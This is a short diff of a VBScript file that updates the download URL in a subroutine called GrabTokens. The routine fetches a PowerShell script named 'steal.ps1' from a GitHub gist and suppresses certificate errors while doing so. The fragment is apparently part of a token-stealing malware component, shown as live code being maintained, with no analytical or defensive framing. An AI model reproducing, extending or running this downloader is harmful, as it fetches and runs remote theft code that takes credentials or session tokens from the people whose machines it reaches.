@@ -217,7 +217,7 @@ End Sub
 Sub GrabTokens(targetWH)
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/lozix94-afk/172084531c9168c0fe4b4cacc5bb0a45/raw/fafdd28a160a6bb76c94aaddac7ae126964d7770/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/lozix94-afk/172084531c9168c0fe4b4cacc5bb0a45/raw/127a7a0f6723e9b88492fe4c7e5e533e140b1d06/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Sub
     Dim pc: pc = xh.responseText
